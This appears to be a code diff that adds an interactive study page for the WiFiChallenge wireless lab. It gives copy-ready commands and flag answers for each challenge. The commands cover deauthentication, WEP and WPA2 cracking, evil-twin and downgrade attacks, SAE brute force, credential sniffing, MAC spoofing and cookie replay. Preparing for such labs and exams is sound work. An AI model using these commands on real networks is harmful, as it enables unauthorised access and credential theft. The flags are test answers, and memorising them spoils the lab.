+function escHtml(s){return s.replace(/&amp;/g,'&amp;amp;').replace(/&lt;/g,'&amp;lt;').replace(/&gt;/g,'&amp;gt;');}
+
+function renderNav(){
+  const nav = document.getElementById('nav');
+  nav.innerHTML = '';
+  scenarios.forEach((s,i)=&gt;{
+    const btn = document.createElement('button');
+    btn.className = `nav-btn ${s.cat}`;
+    btn.textContent = s.title;
+    btn.onclick = ()=&gt; showScenario(i);
+    nav.appendChild(btn);
+  });
+}
+
+function showScenario(idx){
+  document.querySelectorAll('.nav-btn').forEach((b,i)=&gt; b.classList.toggle('active', i===idx));
+  document.querySelectorAll('.scenario').forEach(s=&gt; s.classList.remove('active'));
+  const el = document.getElementById('sc-'+idx);
+  if(el) el.classList.add('active');
+}
+
+function renderAll(){
+  const container = document.getElementById('scenarios');
+  container.innerHTML = '';
+  scenarios.forEach((sc,si)=&gt;{
+    const div = document.createElement('div');
+    div.className = 'scenario';
+    div.id = 'sc-'+si;
+    let html = `&lt;div class=&quot;scenario-title&quot;&gt;${escHtml(sc.title)}&lt;/div&gt;&lt;div class=&quot;scenario-desc&quot;&gt;${escHtml(sc.desc)}&lt;/div&gt;`;
+    sc.steps.forEach((step,stepi)=&gt;{
+      html += `&lt;div class=&quot;step&quot;&gt;&lt;div class=&quot;step-header&quot;&gt;&lt;span class=&quot;step-num&quot;&gt;${stepi+1}&lt;/span&gt;&lt;span class=&quot;step-title&quot;&gt;${escHtml(step.title)}&lt;/span&gt;${step.note?`&lt;span class=&quot;step-note&quot;&gt;${escHtml(step.note)}&lt;/span&gt;`:''}&lt;/div&gt;&lt;div class=&quot;step-body&quot;&gt;`;
+      if(step.cmds){
+        step.cmds.forEach(cmd=&gt;{
+          const rawId = `cmd-${si}-${stepi}-${Math.random().toString(36).substr(2,5)}`;
+          html += `&lt;div class=&quot;cmd-block&quot;&gt;${cmd.note?`&lt;div class=&quot;label&quot;&gt;${escHtml(cmd.note)}&lt;/div&gt;`:''}`;
+          html += `&lt;div class=&quot;cmd&quot; data-raw=&quot;${escHtml(cmd.c)}&quot; id=&quot;${rawId}&quot;&gt;${substitute(cmd.c)}&lt;/div&gt;`;
+          html += `&lt;button class=&quot;copy-btn&quot; onclick=&quot;copyCmd('${rawId}','${escHtml(cmd.c)}')&quot;&gt;Copy&lt;/button&gt;&lt;/div&gt;`;
+        });
+      }
+      if(step.conf){
+        const confId = `conf-${si}-${stepi}`;
+        html += `&lt;div class=&quot;cmd-block&quot;&gt;&lt;div class=&quot;conf-block&quot; id=&quot;${confId}&quot; data-raw=&quot;${escHtml(step.conf)}&quot;&gt;${substitute(step.conf)}&lt;/div&gt;`;
+        html += `&lt;button class=&quot;copy-btn&quot; onclick=&quot;copyConf('${confId}','${escHtml(step.conf)}')&quot;&gt;Copy&lt;/button&gt;&lt;/div&gt;`;
+      }
+      html += '&lt;/div&gt;&lt;/div&gt;';
+    });
+    div.innerHTML = html;
+    container.appendChild(div);
+  });
+}
+
+function copyCmd(elId, rawTemplate){
+  const text = getRawText(rawTemplate.replace(/&amp;amp;/g,'&amp;').replace(/&amp;lt;/g,'&lt;').replace(/&amp;gt;/g,'&gt;'));
+  navigator.clipboard.writeText(text).then(()=&gt;{
+    const btn = document.querySelector(`#${elId}`).parentElement.querySelector('.copy-btn');
+    btn.textContent = 'Copied!';
+    setTimeout(()=&gt; btn.textContent='Copy', 1500);
+  });
+}
+function copyConf(elId, rawTemplate){
+  const text = getRawText(rawTemplate.replace(/&amp;amp;/g,'&amp;').replace(/&amp;lt;/g,'&lt;').replace(/&amp;gt;/g,'&gt;'));
+  navigator.clipboard.writeText(text).then(()=&gt;{
+    const btn = document.querySelector(`#${elId}`).parentElement.querySelector('.copy-btn');
+    btn.textContent = 'Copied!';
+    setTimeout(()=&gt; btn.textContent='Copy', 1500);
+  });
+}
+
+// Re-render commands when params change
+document.getElementById('params').addEventListener('input', ()=&gt;{
+  document.querySelectorAll('.cmd').forEach(el=&gt;{
+    const raw = el.getAttribute('data-raw');
+    if(raw) el.innerHTML = substitute(raw.replace(/&amp;amp;/g,'&amp;').replace(/&amp;lt;/g,'&lt;').replace(/&amp;gt;/g,'&gt;'));
+  });
+  document.querySelectorAll('.conf-block').forEach(el=&gt;{
+    const raw = el.getAttribute('data-raw');
+    if(raw) el.innerHTML = substitute(raw.replace(/&amp;amp;/g,'&amp;').replace(/&amp;lt;/g,'&lt;').replace(/&amp;gt;/g,'&gt;'));
+  });
+});
+
+renderNav();
+renderAll();
+showScenario(0);
+&lt;/script&gt;
+&lt;/body&gt;
+&lt;/html&gt;
+"></iframe></div>
+</div>
+<script>
+const RESET=`# 0) Full reset — clean slate, resume anytime
+sudo sh -c 'rfkill unblock wifi; pkill -9 -x wpa_supplicant; pkill -9 -x hostapd; pkill -9 -x dhclient; yes n 2>/dev/null | timeout 20 airmon-ng check kill >/dev/null 2>&1; pkill -9 -f "berate_ap|eaphammer|wpa_sycophant|hostapd-mana|create_ap" 2>/dev/null; for i in $(iw dev | awk "/Interface/{print \\$2}" | grep -E "^ap[0-9]"); do iw dev "$i" del 2>/dev/null; done; for i in $(iw dev | awk "/Interface/{print \\$2}" | grep "^wlan"); do iw dev "$i" del 2>/dev/null; done; n=0; for p in $(ls /sys/class/ieee80211 | sort); do iw phy "$p" interface add "wlan$n" type managed 2>/dev/null; ip link set "wlan$n" up 2>/dev/null; n=$((n+1)); done; rm -f /var/run/wpa_supplicant/* 2>/dev/null; systemctl restart NetworkManager --no-block; sleep 3; iw dev | awk "/Interface/{print \\$2}"'
+# 1) Kill interfering services
+yes n 2>/dev/null | sudo timeout 20 airmon-ng check kill >/dev/null 2>&1
+# 2) Start monitor mode -> {{MON}} (non-interactive; clears stale monitor vifs so airmon can't prompt on a bare phy or skip)
+for m in $(iw dev | awk '/Interface/{i=$2} /type monitor/{print i}'); do sudo iw dev "$m" del 2>/dev/null; done; [ -e /sys/class/net/{{IFACE}} ] || sudo iw phy "$(ls /sys/class/ieee80211 | sort | head -1)" interface add {{IFACE}} type managed 2>/dev/null; yes n 2>/dev/null | sudo airmon-ng start {{IFACE}} >/dev/null 2>&1
+# 3) Confirm
+iwconfig {{MON}} 2>/dev/null | grep -o Mode:Monitor          # expect Mode:Monitor`;
+
+/* global interface/env vars + generic target vars (seeded per challenge from verify-log.md) */
+const GLOBALS={IFACE:"wlan0",MON:"wlan0mon",WORDLIST:"/home/user/rockyou-top100000.txt",EXAM_DIR:"/home/user/wifi",
+  CONNECT_IFACE:"wlan2",CLIENT_IFACE:"wlan3",ROGUE_IFACE:"wlan5",AP_IFACE:"wlan3",DEAUTH_IFACE:"wlan2",DEAUTH_MON:"wlan2mon",
+  BSSID:"",CH:"",CLIENT:"",ESSID:"",PASSWORD:"",FREQ:"",GW:"",SERVER:"",PEER:"",COOKIE:"",PORTAL_USER:"",PORTAL_PASS:"",AUTH_CLIENT:"",IDENTITY:"",PORTAL_IP:"192.168.7.1",CERT_C:"ES",CERT_ST:"Madrid",CERT_L:"Madrid",CERT_O:"WiFiChallenge",CERT_CA_CN:"radius.wifichallenge.com",CERT_CA_EMAIL:"ca@WiFiChallenge.com",CERT_SRV_EMAIL:"server@WiFiChallenge.com",MYMAC:"",PIN:"12345670",XOR:"keystream.xor",CAP:"/home/user/wifi/scan-01.cap",HASH:"hash.22000"};
+
+/* connect-kit builders (parameterized one-liners) */
+const KIT={
+ open:[{label:"Write open .conf",cmd:`printf 'network={\\n ssid="{{ESSID}}"\\n key_mgmt=NONE\\n scan_ssid=1\\n}\\n' > ~/open.conf`,what:"One-line open-network supplicant config.",success:"~/open.conf written",term:false},
+   {label:"Connect",cmd:`sudo wpa_supplicant -Dnl80211 -i {{CONNECT_IFACE}} -c ~/open.conf`,what:"Associate (no key). Keeps running — leave it.",success:"CTRL-EVENT-CONNECTED",term:true},
+   {label:"Get an IP",cmd:`sudo dhclient {{CONNECT_IFACE}} -v`,what:"DHCP lease on the joined network.",success:"bound to an IP",term:false},
+   {label:"Prove access + grab flag",cmd:`gw=$(ip -4 -o addr show {{CONNECT_IFACE}} 2>/dev/null | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/'); echo "gateway=$gw"; curl -s --max-time 5 http://$gw/ | grep -ia flag; sudo arp-scan -I {{CONNECT_IFACE}} --localnet 2>/dev/null | head`,what:"Proof of L3 access — hit the gateway for a flag and sweep the subnet.",success:"flag / live hosts seen",term:false}],
+ psk:[{label:"Write PSK .conf",cmd:`printf 'network={\\n ssid="{{ESSID}}"\\n psk="{{PASSWORD}}"\\n scan_ssid=1\\n key_mgmt=WPA-PSK\\n proto=WPA2\\n}\\n' > ~/psk.conf`,what:"One-line WPA2-PSK supplicant config using the cracked password.",success:"~/psk.conf written",term:false},
+   {label:"Connect",cmd:`sudo wpa_supplicant -Dnl80211 -i {{CLIENT_IFACE}} -c ~/psk.conf`,what:"Associate with the PSK. Keeps running — leave it.",success:"CTRL-EVENT-CONNECTED",term:true},
+   {label:"Get an IP",cmd:`sudo dhclient {{CLIENT_IFACE}} -v`,what:"DHCP lease on the PSK network.",success:"bound to an IP",term:false},
+   {label:"Prove access + grab flag",cmd:`gw=$(ip -4 -o addr show {{CLIENT_IFACE}} 2>/dev/null | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/'); echo "gateway=$gw"; curl -s --max-time 5 http://$gw/ | grep -ia flag; sudo arp-scan -I {{CLIENT_IFACE}} --localnet 2>/dev/null | head`,what:"Proof of L3 access — hit the gateway for a flag and sweep the subnet.",success:"flag / live hosts seen",term:false}],
+ wep:[{label:"Write WEP .conf",cmd:`printf 'network={\\n ssid="{{ESSID}}"\\n key_mgmt=NONE\\n wep_key0={{PASSWORD}}\\n wep_tx_keyidx=0\\n}\\n' > ~/wep.conf`,what:"One-line WEP supplicant config using the recovered key.",success:"~/wep.conf written",term:false},
+   {label:"Connect",cmd:`sudo wpa_supplicant -Dnl80211 -i {{CLIENT_IFACE}} -c ~/wep.conf`,what:"Associate with the WEP key. Keeps running.",success:"CTRL-EVENT-CONNECTED",term:true},
+   {label:"Get an IP",cmd:`sudo dhclient {{CLIENT_IFACE}} -v`,what:"DHCP lease on the WEP network.",success:"bound to an IP",term:false},
+   {label:"Prove access + grab flag",cmd:`gw=$(ip -4 -o addr show {{CLIENT_IFACE}} 2>/dev/null | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/'); echo "gateway=$gw"; curl -s --max-time 5 http://$gw/ | grep -ia flag; sudo arp-scan -I {{CLIENT_IFACE}} --localnet 2>/dev/null | head`,what:"Proof of L3 access — hit the gateway for a flag and sweep the subnet.",success:"flag / live hosts seen",term:false}],
+ sae:[{label:"Write SAE .conf",cmd:`printf 'network={\\n ssid="{{ESSID}}"\\n key_mgmt=SAE\\n psk="{{PASSWORD}}"\\n ieee80211w=2\\n scan_ssid=1\\n}\\n' > ~/sae.conf`,what:"One-line WPA3-SAE supplicant config (MFP required).",success:"~/sae.conf written",term:false},
+   {label:"Connect",cmd:`sudo wpa_supplicant -Dnl80211 -i {{CLIENT_IFACE}} -c ~/sae.conf`,what:"Associate with SAE. Keeps running.",success:"CTRL-EVENT-CONNECTED",term:true},
+   {label:"Get an IP",cmd:`sudo dhclient {{CLIENT_IFACE}} -v`,what:"DHCP lease on the SAE network.",success:"bound to an IP",term:false},
+   {label:"Prove access + grab flag",cmd:`gw=$(ip -4 -o addr show {{CLIENT_IFACE}} 2>/dev/null | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/'); echo "gateway=$gw"; curl -s --max-time 5 http://$gw/ | grep -ia flag; sudo arp-scan -I {{CLIENT_IFACE}} --localnet 2>/dev/null | head`,what:"Proof of L3 access — hit the gateway for a flag and sweep the subnet.",success:"flag / live hosts seen",term:false}],
+ eappeap:[{label:"Write EAP-PEAP .conf",cmd:`printf 'network={\\n ssid="{{ESSID}}"\\n scan_ssid=1\\n key_mgmt=WPA-EAP\\n eap=PEAP\\n identity="{{IDENTITY}}"\\n password="{{PASSWORD}}"\\n phase1="peaplabel=0"\\n phase2="auth=MSCHAPV2"\\n}\\n' > ~/eappeap.conf`,what:"PEAP-MSCHAPv2 supplicant config with the recovered creds.",success:"~/eappeap.conf written",term:false},
+   {label:"Connect",cmd:`sudo wpa_supplicant -Dnl80211 -i {{CLIENT_IFACE}} -c ~/eappeap.conf`,what:"Authenticate PEAP-MSCHAPv2. Keeps running.",success:"EAP-MSCHAPV2 success -> CONNECTED",term:true},
+   {label:"Get an IP",cmd:`sudo dhclient {{CLIENT_IFACE}} -v`,what:"DHCP lease on the enterprise network.",success:"bound to an IP",term:false},
+   {label:"Prove access + grab flag",cmd:`gw=$(ip -4 -o addr show {{CLIENT_IFACE}} 2>/dev/null | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/'); echo "gateway=$gw"; curl -s --max-time 5 http://$gw/ | grep -ia flag; sudo arp-scan -I {{CLIENT_IFACE}} --localnet 2>/dev/null | head`,what:"Proof of L3 access — hit the gateway for a flag and sweep the subnet.",success:"flag / live hosts seen",term:false}],
+ eaptls:[{label:"Write EAP-TLS .conf",cmd:`printf 'network={\\n ssid="{{ESSID}}"\\n scan_ssid=1\\n key_mgmt=WPA-EAP\\n eap=TLS\\n identity="{{IDENTITY}}"\\n ca_cert="./ca.crt"\\n client_cert="./client.crt"\\n private_key="./client.key"\\n private_key_passwd="whatever"\\n}\\n' > /home/user/Downloads/eaptls.conf`,what:"EAP-TLS config using the forged client cert (paths relative to ~/Downloads).",success:"eaptls.conf written",term:false},
+   {label:"Connect (EAP-TLS)",cmd:`cd /home/user/Downloads && sudo wpa_supplicant -Dnl80211 -i {{CLIENT_IFACE}} -c eaptls.conf`,what:"Associate with the client certificate from ~/Downloads. Keeps running.",success:"CTRL-EVENT-CONNECTED",term:true},
+   {label:"Get an IP",cmd:`sudo dhclient {{CLIENT_IFACE}} -v`,what:"DHCP lease on wifi-global.",success:"bound to an IP",term:false},
+   {label:"Prove access + grab flag",cmd:`gw=$(ip -4 -o addr show {{CLIENT_IFACE}} 2>/dev/null | awk '{print $4}' | cut -d/ -f1 | sed 's/[0-9]*$/1/'); echo "gateway=$gw"; curl -s --max-time 5 http://$gw/ | grep -ia flag; sudo arp-scan -I {{CLIENT_IFACE}} --localnet 2>/dev/null | head`,what:"Proof of L3 access — hit the gateway for a flag and sweep the subnet.",success:"flag / live hosts seen",term:false}]
+};
+
+const RS={label:"ALWAYS START HERE",ref:"RESET",what:"Clean slate — rebuild interfaces, monitor mode. Resume any challenge from here. (Never touches the wired uplink eth1.)",success:"step 3 shows Mode:Monitor",term:false};
+function C(o){let steps=[];if(!o.noreset)steps.push(Object.assign({},RS));(o.steps||[]).forEach(s=>{if(s.kit)KIT[s.kit].forEach(k=>steps.push(Object.assign({},k)));else steps.push(s);});o.steps=steps;o.steps.forEach((s,i)=>s.n=i+1);return o;}
+
+const DATA={classes:[
+ {id:"setup",name:"Setup",pc:"setup",intro:"Wired VM access (SSH/RDP) — not a radio attack, so no §RESET.",challenges:[
+   C({id:"ch00",number:"00",title:"VM /root/flag.txt",flag:"flag{2162ae75cdefc5f731dfed4efa8b92743d1fb556}",noreset:true,discovered:{},steps:[
+     {label:"Escalate & read flag",cmd:"sudo su\ncat /root/flag.txt",what:"You're already on the VM; become root and read the flag.",success:"flag printed",term:false}]})]},
+ {id:"recon",name:"Recon",pc:"recon",intro:"Find channels, client MACs, probed SSIDs, and reveal hidden networks.",challenges:[
+   C({id:"ch01",number:"01",title:"wifi-global channel",flag:"44",discovered:{ESSID:"wifi-global"},steps:[
+     {label:"Scan all bands",cmd:"sudo airodump-ng {{MON}} --band abg -w {{EXAM_DIR}}/scan",what:"{{ESSID}} shows its operating channel in the CH column.",success:"{{ESSID}} row shows CH 44",term:false}]}),
+   C({id:"ch02",number:"02",title:"wifi-IT client MAC",flag:"10:F9:6F:AC:53:52",discovered:{ESSID:"wifi-IT",BSSID:"F0:9F:C2:1A:CA:25",CH:"11"},steps:[
+     {label:"Find the channel",cmd:"sudo airodump-ng {{MON}} --band abg -w {{EXAM_DIR}}/scan",what:"Locate {{ESSID}} ({{BSSID}}) and its channel.",success:"{{ESSID}} visible, CH {{CH}}",term:false},
+     {label:"Lock channel, list stations",cmd:"rm -f {{EXAM_DIR}}/scanc11-0* 2>/dev/null\nsudo airodump-ng {{MON}} -c {{CH}} --bssid {{BSSID}} -w {{EXAM_DIR}}/scanc11",what:"The STATION row under {{BSSID}} is the client MAC. (The rm guard keeps scanc11-01.cap fresh for §14's MFP check.)",success:"client MAC listed",term:true}]}),
+   C({id:"ch03",number:"03",title:"probe of a client (wifi- format)",flag:"wifi-offices",discovered:{CLIENT:"78:c1:a7:bf:72:46"},steps:[
+     {label:"Capture probe requests",cmd:"rm -f {{EXAM_DIR}}/probe3-0* 2>/dev/null\nsudo airodump-ng {{MON}} --band bg -w {{EXAM_DIR}}/probe3",what:"Probe-request frames leak the SSIDs a client searches for. Let it run ~45s, then Ctrl+C.",success:"probe3-01.cap written",term:true},
+     {label:"Extract + hex-decode this client's probes",cmd:"tshark -r {{EXAM_DIR}}/probe3-01.cap -Y 'wlan.fc.type_subtype==0x04 && wlan.sa=={{CLIENT}}' -T fields -e wlan.ssid 2>/dev/null | sort -u | while read h; do [ -n \"$h\" ] && printf '%s -> %s\\n' \"$h\" \"$(printf %s \"$h\" | xxd -r -p)\"; done",what:"tshark prints wlan.ssid as HEX, so decode it. Client {{CLIENT}} probes Jason + wifi-offices; the wifi- one is the answer.",success:"...6573 -> wifi-offices",term:false}]}),
+   C({id:"ch04",number:"04",title:"hidden ESSID",flag:"wifi-free",discovered:{BSSID:"F0:9F:C2:6A:88:26",CH:"11"},steps:[
+     {label:"Build wifi- prefixed wordlist",cmd:"awk '{print \"wifi-\" $1}' {{WORDLIST}} > /home/user/wifi-rockyou.txt",what:"All lab SSIDs start with 'wifi-', so prefix the wordlist.",success:"wifi-rockyou.txt written",term:false},
+     {label:"Brute the cloaked SSID",cmd:"sudo iwconfig {{MON}} channel {{CH}}\nsudo mdk4 {{MON}} p -t {{BSSID}} -f /home/user/wifi-rockyou.txt",what:"No client is associated, so probe each candidate name until the AP responds.",success:"Probe Response ... SSID wifi-free",term:false}]})]},
+ {id:"open",name:"Open",pc:"open",intro:"No encryption. Flags behind a default-cred admin page / captive portal.",challenges:[
+   C({id:"ch05",number:"05",title:"hidden AP default-cred flag",flag:"flag{680efaa62f7e953c24667285173711bc6bb6d3ff}",discovered:{ESSID:"wifi-free",GW:"192.168.16.1"},steps:[
+     {kit:"open"},
+     {label:"Log in with default creds",cmd:"curl -s -c /tmp/cj -d 'Username=admin&Password=admin&Submit=Authenticate' http://{{GW}}/login.php\ncurl -s -b /tmp/cj http://{{GW}}/index.php | grep -oiE 'flag\\{[^}]*\\}'",what:"The router admin panel at {{GW}} accepts admin/admin; the flag is on the authed page.",success:"flag printed",term:false}]}),
+   C({id:"ch06",number:"06",title:"wifi-guest router flag (portal bypass)",flag:"flag{561004e3f4fd9fe640ecc0c411ac3129a4e08629}",discovered:{ESSID:"wifi-guest",BSSID:"F0:9F:C2:71:22:10",CH:"6",GW:"192.168.10.1",AUTH_CLIENT:"b0:72:bf:44:b0:49",PORTAL_USER:"free1",PORTAL_PASS:"Jyl1iq8UajZ1fEK"},steps:[
+     {kit:"open"},
+     {label:"Capture the portal login POST",cmd:"rm -f {{EXAM_DIR}}/gcap-0* 2>/dev/null\nsudo airodump-ng {{MON}} -c {{CH}} --bssid {{BSSID}} -w {{EXAM_DIR}}/gcap",what:"wifi-guest is OPN, so a real client's HTTP POST login is in the clear. Run ~90s, Ctrl+C.",success:"POST in capture",term:true},
+     {label:"Read sniffed creds",cmd:"tshark -r {{EXAM_DIR}}/gcap-01.cap -Y 'http.request.method==\"POST\"' -T fields -e urlencoded-form.key -e urlencoded-form.value | sort -u",what:"Recovers {{PORTAL_USER}}:{{PORTAL_PASS}} (and free2).",success:"{{PORTAL_USER}} creds shown",term:false},
+     {label:"Spoof an authorized client + reconnect",cmd:"sudo pkill -9 -x wpa_supplicant 2>/dev/null\nsudo ip link set {{CONNECT_IFACE}} down\nsudo macchanger -m {{AUTH_CLIENT}} {{CONNECT_IFACE}}\nsudo ip link set {{CONNECT_IFACE}} up\nsudo wpa_supplicant -B -Dnl80211 -i {{CONNECT_IFACE}} -c ~/open.conf\nsudo dhclient {{CONNECT_IFACE}} -v",what:"Kill the first supplicant, then bypass the openNDS portal by wearing an authorized client's MAC (511->302).",success:"portal returns 302",term:false},
+     {label:"Log in as the sniffed user",cmd:"curl -s -c /tmp/gj -d 'Username={{PORTAL_USER}}&Password={{PORTAL_PASS}}&Submit=Login' http://{{GW}}/login.php\ncurl -s -b /tmp/gj http://{{GW}}/index.php | grep -oiE 'flag\\{[^}]*\\}'",what:"admin says 'no key on this segment' — the sniffed {{PORTAL_USER}} credential holds the flag.",success:"flag printed",term:false}]})]},
+ {id:"wep",name:"WEP",pc:"wep",intro:"RC4 with repeating IVs — collect IVs and the key falls out. OSWP-safe manual path is the default; besside-ng is a labelled non-OSWP shortcut.",challenges:[
+   C({id:"ch07",number:"07",title:"wifi-old WEP key",flag:"11:BB:33:CD:55",discovered:{ESSID:"wifi-old",BSSID:"F0:9F:C2:71:22:11",CH:"3",PASSWORD:"11:BB:33:CD:55"},steps:[
+     {label:"Capture IVs (OSWP path)",cmd:"rm -f {{EXAM_DIR}}/wep-0* 2>/dev/null\nsudo airodump-ng {{MON}} -c {{CH}} --bssid {{BSSID}} -w {{EXAM_DIR}}/wep",what:"Record data frames; each carries an IV (need ~10k for PTW).",success:"#Data climbing",term:true},
+     {label:"Fake auth + ARP replay",cmd:"sudo aireplay-ng -1 0 -a {{BSSID}} {{MON}}\nsudo aireplay-ng -3 -b {{BSSID}} {{MON}}",what:"Associate, then replay ARP so the AP pumps fresh IVs.",success:"got IVs / ARP packets",term:true},
+     {label:"Crack the key",cmd:"sudo aircrack-ng -b {{BSSID}} {{EXAM_DIR}}/wep-01.cap",what:"PTW statistical attack on the IVs.",success:"KEY FOUND! [ 11:BB:33:CD:55 ]",term:false},
+     {kit:"wep"},
+     {label:"Shortcut (NOT OSWP): besside-ng",cmd:"sudo besside-ng -b {{BSSID}} -c {{CH}} {{MON}}",what:"Automates the whole WEP attack. Banned on OSWP — study only.",success:"KEY FOUND",term:true,shortcut:true}]})]},
+ {id:"wpa2psk",name:"WPA2-Personal (PSK)",pc:"wpa2psk",intro:"Capture a 4-way handshake or clientless rogue half-handshake, then crack offline.",challenges:[
+   C({id:"ch08",number:"08",title:"wifi-mobile AP password",flag:"starwars1",discovered:{ESSID:"wifi-mobile",BSSID:"F0:9F:C2:71:22:12",CH:"6"},steps:[
+     {label:"Capture the handshake",cmd:"rm -f {{EXAM_DIR}}/mob-0* 2>/dev/null\nsudo airodump-ng {{MON}} -c {{CH}} --bssid {{BSSID}} -w {{EXAM_DIR}}/mob",what:"Record the EAPOL 4-way when a client reconnects.",success:"WPA handshake: {{BSSID}}",term:true},
+     {label:"Force the handshake (deauth)",cmd:"sudo aireplay-ng -0 10 -a {{BSSID}} {{MON}}",what:"Deauth so a client reconnects and we grab the handshake.",success:"handshake line appears",term:true},
+     {label:"Crack PSK",cmd:"sudo aircrack-ng -b {{BSSID}} -w {{WORDLIST}} {{EXAM_DIR}}/mob-01.cap",what:"Dictionary attack on the handshake.",success:"KEY FOUND! [ starwars1 ]",term:false}]}),
+   C({id:"ch09",number:"09",title:"wifi-mobile web server IP",flag:"192.168.2.1",discovered:{ESSID:"wifi-mobile",PASSWORD:"starwars1"},steps:[
+     {label:"Decrypt captured traffic",cmd:"airdecap-ng -e {{ESSID}} -p {{PASSWORD}} {{EXAM_DIR}}/mob-01.cap",what:"Use the PSK to decrypt the ch08 capture into *-dec.cap.",success:"decrypted WPA packets > 0",term:false},
+     {label:"Find the HTTP server + cookie",cmd:"tshark -r {{EXAM_DIR}}/mob-01-dec.cap -Y http -T fields -e ip.dst -e http.request.full_uri -e http.cookie | sort -u",what:"Decrypted HTTP goes to 192.168.2.1/lab.php. If two PHPSESSID cookies appear, use the valid user session (the panel pre-seeds COOKIE={{COOKIE}}) for §10.",success:"192.168.2.1 shown",term:false}]}),
+   C({id:"ch10",number:"10",title:"wifi-mobile flag (stolen cookie)",flag:"flag{2d5931f342c034a7e9d69f97fe23d13121898bc8}",discovered:{ESSID:"wifi-mobile",PASSWORD:"starwars1",SERVER:"192.168.2.1",COOKIE:"f5773fe81f3f9073f03f021f316ea322",CLIENT_IFACE:"wlan3"},steps:[
+     {kit:"psk"},
+     {label:"Replay the stolen cookie",cmd:"curl -s -b 'PHPSESSID={{COOKIE}}' http://{{SERVER}}/ | grep -oiE 'flag\\{[^}]*\\}'",what:"The decrypted PHPSESSID ({{COOKIE}}, from §09) logs you in as that user; the flag is on the index page.",success:"flag printed",term:false}]}),
+   C({id:"ch11",number:"11",title:"wifi-mobile client isolation",flag:"flag{edfdf342848f5559bce9750c98b7018da3d9270e}",discovered:{ESSID:"wifi-mobile",PASSWORD:"starwars1",PEER:"192.168.2.7",CLIENT_IFACE:"wlan3"},steps:[
+     {kit:"psk"},
+     {label:"Enumerate peers",cmd:"sudo arp-scan -I {{CLIENT_IFACE}} -l",what:"You must be connected first (the kit above). Lists other clients — if reachable, there's no isolation.",success:"192.168.2.7 / .8 listed",term:false},
+     {label:"Read the other user's server",cmd:"curl -s http://{{PEER}}/ | grep -oiE 'flag\\{[^}]*\\}'",what:"No isolation -> curl the peer {{PEER}} for its flag.",success:"flag printed",term:false}]}),
+   C({id:"ch12",number:"12",title:"wifi-office(s) password (rogue AP)",flag:"password1",discovered:{ESSID:"wifi-offices",CH:"1"},steps:[
+     {label:"Rogue AP for wifi-offices",cmd:"printf 'interface={{ROGUE_IFACE}}\\ndriver=nl80211\\nhw_mode=g\\nchannel={{CH}}\\nssid={{ESSID}}\\nmana_wpaout=/home/user/hostapd-office.hccapx\\nwpa=2\\nwpa_key_mgmt=WPA-PSK\\nwpa_pairwise=TKIP CCMP\\nwpa_passphrase=12345678\\n' > ~/hostapd-office.conf\nsudo hostapd-mana ~/hostapd-office.conf",what:"A probing client ({{ESSID}} in its Probes) associates and leaks a half-handshake.",success:"AP-STA-POSSIBLE-PSK-MISMATCH",term:true},
+     {label:"Capture it over the air",cmd:"rm -f {{EXAM_DIR}}/office-0* 2>/dev/null\nsudo airodump-ng {{MON}} -c {{CH}} -w {{EXAM_DIR}}/office --output-format pcap",what:"Record the EAPOL M1/M2 the client sends to the twin.",success:"office-01.cap grows",term:true},
+     {label:"Convert + crack",cmd:"hcxpcapngtool {{EXAM_DIR}}/office-01.cap -o /home/user/office.22000\nhashcat -a 0 -m 22000 /home/user/office.22000 {{WORDLIST}} --force",what:"hccapx from this build is non-standard, so crack the OTA capture via 22000.",success:"...:wifi-offices:password1",term:false}]})]},
+ {id:"wpa3sae",name:"WPA3-Personal (SAE)",pc:"wpa3sae",intro:"SAE resists offline cracking — brute online (wacker) or downgrade a transition-mode client to WPA2.",challenges:[
+   C({id:"ch13",number:"13",title:"wifi-management password",flag:"chocolate1",discovered:{ESSID:"wifi-management",BSSID:"F0:9F:C2:11:0A:24",FREQ:"2462",PASSWORD:"chocolate1"},steps:[
+     {label:"Online SAE brute (wacker)",cmd:"sudo sh -c 'cd /home/user/tools/wacker && exec python3 wacker.py --wordlist {{WORDLIST}} --interface {{CONNECT_IFACE}} --bssid {{BSSID}} --ssid {{ESSID}} --freq {{FREQ}}'",what:"wacker drives a patched wpa_supplicant to try SAE passphrases online (ch11 = freq 2462). Run via sudo sh -c so it executes from its root-owned dir (relative wpa_supplicant path).",success:"Found the password: 'chocolate1'",term:false},
+     {kit:"sae"}]}),
+   C({id:"ch14",number:"14",title:"wifi-IT password (WPA2 downgrade)",flag:"bubblegum",discovered:{ESSID:"wifi-IT",BSSID:"F0:9F:C2:1A:CA:25",CLIENT:"10:F9:6F:AC:53:52",CH:"11",PASSWORD:"bubblegum"},steps:[
+     {label:"Check MFP is OFF",cmd:"tshark -r {{EXAM_DIR}}/scanc11-01.cap -Y 'wlan.rsn.capabilities.mfpr==1'",what:"Downgrade only works if 802.11w (MFP) is not required. (scanc11-01.cap is from §02.)",success:"no MFP-required frames",term:false},
+     {label:"WPA2 downgrade twin",cmd:"printf 'interface={{ROGUE_IFACE}}\\ndriver=nl80211\\nhw_mode=g\\nchannel={{CH}}\\nssid={{ESSID}}\\nmana_wpaout=/home/user/hostapd-it.hccapx\\nwpa=2\\nwpa_key_mgmt=WPA-PSK\\nwpa_pairwise=TKIP CCMP\\nwpa_passphrase=12345678\\n' > ~/hostapd-it.conf\nsudo hostapd-mana ~/hostapd-it.conf",what:"Offer a WPA2 variant of {{ESSID}} so the SAE/PSK client hands a crackable handshake.",success:"AP-STA-POSSIBLE-PSK-MISMATCH {{CLIENT}}",term:true},
+     {label:"OTA capture + deauth client",cmd:"rm -f {{EXAM_DIR}}/it-0* 2>/dev/null\nsudo airodump-ng {{MON}} -c {{CH}} -w {{EXAM_DIR}}/it --output-format pcap\nsudo aireplay-ng -0 6 -a {{BSSID}} -c {{CLIENT}} {{MON}}",what:"Push the client to the twin and record its handshake.",success:"it-01.cap has EAPOL",term:true},
+     {label:"Convert + crack",cmd:"hcxpcapngtool {{EXAM_DIR}}/it-01.cap -o /home/user/it.22000\nhashcat -a 0 -m 22000 /home/user/it.22000 {{WORDLIST}} --force",what:"Crack the downgraded WPA2 handshake.",success:"...:wifi-IT:bubblegum",term:false},
+     {kit:"sae"}]})]},
